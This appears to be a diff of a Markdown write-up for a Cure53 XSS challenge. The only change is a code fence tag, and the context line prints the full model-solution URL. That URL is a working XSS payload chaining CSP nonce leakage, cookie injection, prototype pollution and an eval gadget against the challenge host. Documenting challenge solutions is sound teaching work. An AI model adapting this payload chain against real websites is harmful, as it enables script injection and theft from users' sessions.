@@ -8,7 +8,7 @@ This time, the challenge was themed after Chinese New Year involving several ani
 Below you can find the model solution we created to prove to ourselves that it was truly possible to solve the challenge.
 
 **URL:**
-```html
+```
 https://henhouse.cure53.berlin/?key=.element.innerHTML&value=<svg+onload="cookie=%60user=document.body.innerHTML%253Dx.innerText%2Bdocument.scripts[0].nonce%2By.innerText\x2F\x2F;domain=cure53.berlin`;name=`fetch('\x2Ftoken.php').then(x=>x.text()).then(token2=>location=pathway.firstChild.textContent.trim()%2Btoken2%2B\\x60%26xss=<xmp+id=x><iframe+srcdoc=\x27<script+nonce=<\x2Fxmp><xmp+id=y>>alert(document.scripts[0].nonce)<\x2Fscript>\x27><\x2Fxmp><script+id=welcomeMsg><\x2Fscript><p+id=Wo%2526%2523119%3B+x=\x27\\x60)%60;url=new%20webkitURL(secure.href);token1=url.searchParams.get(%27token%27);url.pathname=%27\x2Findex.php\x2F.css%27;url.search=%27file[__proto__][]=\x2Fi%26file[headers][range]=bytes=1082-1091%26file[eval(name)]%26file[dataType]=script%26file[cache]=0%26token=%27%2Btoken1;location=url">
 ```
 
